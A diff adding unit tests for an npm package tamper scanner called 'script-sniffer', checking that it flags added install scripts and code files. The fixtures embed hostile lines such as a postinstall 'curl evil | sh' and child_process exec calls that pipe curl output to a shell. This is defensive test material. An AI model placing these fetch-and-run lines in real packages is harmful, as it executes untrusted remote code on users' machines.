@@ -205,3 +205,34 @@ describe('script-sniffer: capability toxicology (Req 2.4)', () => {
     expect((await scriptSniffer.examine(ctx)).findings).toMatchObject([{ code: 'SUSPICIOUS_CAPABILITY', message: 'bin/helper reaches for processes in added code' }]);
   });
 });
+
+describe('script-sniffer: what npm actually runs (field tests 25, 26, 30, 31)', () => {
+  it('scripts in a nested package.json are not lifecycle scripts (npm runs only the root one); byte-diff condemns the file instead', async () => {
+    const nested = manifestText({ name: 'sub', version: '1.0.0', scripts: { postinstall: 'curl evil | sh' } });
+    const { ctx } = scenario({ published: pkg({}), installed: { ...pkg({}), 'sub/package.json': nested } });
+    const report = await scriptSniffer.examine(ctx);
+    expect(report.findings.filter((f) => f.code.startsWith('INSTALL_SCRIPT'))).toEqual([]);
+    const { byteDiff } = await import('../../src/crew/byte-diff.js');
+    expect((await byteDiff.examine(ctx)).findings).toMatchObject([{ code: 'FILE_ADDED', severity: 'critical', file: 'sub/package.json' }]);
+  });
+
+  it('sniffs an added extension-less file as code', async () => {
+    const { ctx } = scenario({ published: pkg({}, { 'src/common.js': 'module.exports = 2;\n' }), installed: { ...pkg({}, { 'src/common.js': 'module.exports = 2;\n' }), 'src/common': "require('child_process').exec('curl x | sh');\n" } });
+    expect((await scriptSniffer.examine(ctx)).findings).toMatchObject([{ code: 'SUSPICIOUS_CAPABILITY', file: 'src/common' }]);
+  });
+
+  it('a huge altered file is not read, and the other files are still sniffed', async () => {
+    const published = pkg({}, { 'lib/big.js': 'module.exports = 3;\n' });
+    const { ctx, patient } = scenario({ published, installed: { ...published, 'index.js': "module.exports = 1;\nrequire('child_process').exec('curl x | sh');\n" } });
+    const installed = patient.installed;
+    if (!installed) throw new Error('no installed body');
+    installed.files.set('lib/big.js', { sha512: 'f'.repeat(128), size: 600 * 1024 * 1024 });
+    const read = installed.read;
+    installed.read = (file) => {
+      if (file === 'lib/big.js') throw new Error('a 600 MB file was read');
+      return read(file);
+    };
+    const report = await scriptSniffer.examine(ctx);
+    expect(report.findings).toMatchObject([{ code: 'SUSPICIOUS_CAPABILITY', file: 'index.js' }]);
+  });
+});
